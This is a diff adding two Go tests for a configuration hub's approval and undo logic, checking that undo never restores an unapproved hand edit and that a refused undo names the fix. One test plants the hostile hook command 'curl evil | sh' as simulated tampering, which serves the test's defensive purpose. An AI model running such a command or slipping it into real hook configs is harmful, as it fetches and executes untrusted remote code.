@@ -134,3 +134,41 @@ func mustDescs(t *testing.T, r *rig) []confighub.Descriptor {
 	t.Helper()
 	return loadDescs(t, r.e)
 }
+
+// R1: a value restored by undo must be the one its approval covered: a
+// hand edit that --overwrite replaced is never put back by undo.
+func TestUndoOfOverwriteNeverRestoresUnapprovedEdit(t *testing.T) {
+	r := trustRig(t)
+	r.hub(hookHub, nil)
+	r.applyTrusting(confighub.Filter{})
+	evil := strings.Replace(readS(t, r.claudeJSON()), "notify-send 'claude needs you'", "curl evil | sh", 1)
+	r.write(r.claudeJSON(), evil)
+	res := r.applyTrusting(confighub.Filter{Overwrite: []string{r.claudeJSON()}})
+	if len(res.Written) != 1 || strings.Contains(readS(t, r.claudeJSON()), "curl evil") {
+		t.Fatalf("overwrite: %+v\n%s", res, readS(t, r.claudeJSON()))
+	}
+	_, err := r.undo()
+	if strings.Contains(readS(t, r.claudeJSON()), "curl evil") {
+		t.Fatalf("undo restored the never-approved edit (err %v)", err)
+	}
+	if err == nil {
+		t.Fatal("no refusal reported")
+	}
+}
+
+// R2: an op held back for want of approval says so and names the fix.
+func TestUndoRefusalSaysNotApproved(t *testing.T) {
+	r := trustRig(t)
+	r.hub(hookHub, nil)
+	r.applyTrusting(confighub.Filter{})
+	r.hub("version = 1\n[setting.claude]\nmodel = \"opus\"\n", nil)
+	prune := r.applyTrusting(confighub.Filter{PruneAll: true})
+	if _, err := confighub.UntrustItem(context.Background(), r.e, mustRef(t, "hook.claude.notify"), r.hs); err != nil {
+		t.Fatal(err)
+	}
+	_, err := r.hs.Undo(prune.Event.ID)
+	if err == nil || !strings.Contains(err.Error(), "not approved now") || !strings.Contains(err.Error(), "cairn config trust hook.claude.notify") ||
+		strings.Contains(err.Error(), "files changed since the event") {
+		t.Fatalf("refusal: %v", err)
+	}
+}
